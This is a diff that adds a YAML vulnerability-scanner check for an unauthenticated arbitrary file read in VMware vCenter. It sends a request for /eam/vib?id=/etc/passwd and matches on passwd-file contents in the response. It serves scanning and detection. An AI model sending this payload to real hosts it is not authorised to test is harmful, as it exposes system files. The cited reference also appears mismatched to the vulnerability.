@@ -1,0 +1,82 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0480
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /eam/vib?id=/etc/passwd
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第 1 步（来自 nuclei 模板 raw 请求，已去掉 Host/Content-Length 等由引擎自动处理的头）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /eam/vib?id=/etc/passwd
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第 2 步（来自 nuclei 模板 raw 请求，已去掉 Host/Content-Length 等由引擎自动处理的头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 1
+    Target: ""
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      root:/bin/bash
+      root:x:0:0
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-74
+CvssScore: "7.5"
+Fingerprint: ""
+Tech:
+  - vmware
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Vmware vCenter 任意文件读取
+    Description: |-
+      Unauthenticated Arbitrary File Read vulnerability in VMware vCenter. VMware revealed that this vulnerability was patched in 6.5u1, but no CVE was assigned.
+      来自原模板的 matchers，已按本引擎的判定语法逐条映射（matchers-condition 映射为规则链的 and/or）。
+    Solution: 升级到厂商修复版本，并按公告加固配置。
+    AffectedProducts: Vmware
+  en:
+    Name: Vmware vCenter Arbitrary File Read
+    Description: |-
+      Unauthenticated Arbitrary File Read vulnerability in VMware vCenter. VMware revealed that this vulnerability was patched in 6.5u1, but no CVE was assigned.
+      Matchers from the original template, mapped item by item into this engine's judgment syntax (matchers-condition mapped to the and/or of the rule chain).
+    Solution: Upgrade to the vendor's fixed version and harden the configuration according to the advisory.
+    AffectedProducts: Vmware
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dwisiswant0/next-16.2.4-pocs
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
